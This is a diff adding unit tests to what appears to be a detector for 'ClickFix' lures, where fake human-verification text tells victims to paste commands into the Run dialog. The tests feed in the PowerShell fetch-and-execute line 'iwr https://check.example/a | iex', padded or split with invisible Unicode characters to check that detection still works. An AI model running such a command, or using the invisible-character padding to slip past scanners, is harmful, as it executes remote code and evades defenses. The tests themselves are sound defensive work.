@@ -471,3 +471,25 @@ def test_spaces_after_an_installer_dont_hide_what_follows():
 def test_only_known_aka_ms_installers_count(command, known):
     from threadline.clickfix import _known_installer, _plain
     assert _known_installer(_plain(command, 4000)) is known
+
+
+# --- Invisible letters ------------------------------------------------------------
+
+_STEPS_TEXT = "Verify you are human. Press Win + R, then Ctrl + V and press Enter. "
+
+
+@pytest.mark.parametrize("pad", ["\u200b", "\u200c", "\u200d", "\u2060", "\ufeff", "\u00ad", "\u180e",
+                                 "\u200e", "\U000e0020"])
+def test_invisible_letters_dont_push_a_command_out_of_reach(pad):
+    assert assess(pad * 200_000 + _STEPS_TEXT + "iwr https://check.example/a | iex") == LIKELY
+    assert assess(_STEPS_TEXT + pad * 200_000 + "iwr https://check.example/a | iex") == LIKELY
+
+
+def test_invisible_letters_inside_a_word_dont_hide_it():
+    assert assess(_STEPS_TEXT + "i\u200b\u200bwr https://check.example/a | i\u00adex") == LIKELY
+
+
+def test_a_long_run_of_invisible_letters_is_read_quickly():
+    started = time.perf_counter()
+    assess("\u200b" * 2_000_000 + _STEPS_TEXT + "iwr https://check.example/a | iex")
+    assert time.perf_counter() - started < 5
